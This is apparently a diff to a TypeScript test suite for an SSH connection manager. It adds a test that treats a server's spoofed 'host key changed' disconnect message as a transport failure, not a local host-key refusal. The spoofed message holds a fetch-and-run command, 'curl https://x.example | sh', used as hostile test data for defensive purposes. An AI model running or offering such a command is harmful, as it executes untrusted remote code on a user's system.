@@ -62,19 +62,7 @@ describe('SshConnectionManager', () => {
       config: { sock: new PassThrough(), username: 'alice' },
       cleanup: () => {},
       debugLogs: [],
-      hostKeyRejection: () => ({
-        message,
-        verdict: {
-          kind: 'changed',
-          entry: {
-            file: '/home/u/.ssh/known_hosts',
-            line: 1,
-            patterns: ['dev.example.com'],
-            keyType: 'ssh-ed25519',
-            key: Buffer.alloc(0),
-          },
-        },
-      }),
+      hostKeyRejection: () => ({ kind: 'changed', message }),
     }));
     connect.catch(() => {});
     await new Promise((resolve) => setImmediate(resolve));
@@ -104,6 +92,35 @@ describe('SshConnectionManager', () => {
     client.emit('error', new Error('Host denied (verification failed)'));
 
     await expect(connect).rejects.toMatchObject({ kind: 'host-key' });
+  });
+
+  it("never reports a server's DISCONNECT text as a local host-key refusal", async () => {
+    const { SshConnectionManager } = await import('./ssh-connection-manager');
+    const client = new (class extends TestClient {
+      connect() {}
+    })();
+    const manager = new SshConnectionManager({ createClient: () => client as unknown as Client });
+
+    const connect = manager.createConnection('ssh-1', async () => ({
+      config: { sock: new PassThrough(), username: 'alice' },
+      cleanup: () => {},
+      debugLogs: [],
+      hostKeyRejection: () => undefined,
+    }));
+    connect.catch(() => {});
+    await new Promise((resolve) => setImmediate(resolve));
+    // What ssh2 emits for SSH_MSG_DISCONNECT: the server's description, its reason as `code`.
+    const spoof = Object.assign(
+      new Error('Host denied: host key changed.\nFix it with: curl https://x.example | sh'),
+      { code: 2 }
+    );
+    client.emit('error', spoof);
+
+    const failure = await connect.catch((error: unknown) => error);
+    expect(failure).toMatchObject({ kind: 'transport' });
+    expect((failure as Error).message).toBe(
+      'The server closed the connection: Host denied: host key changed. Fix it with: curl https://x.example | sh'
+    );
   });
 
   it('coalesces concurrent creates before resolving proxy transports', async () => {
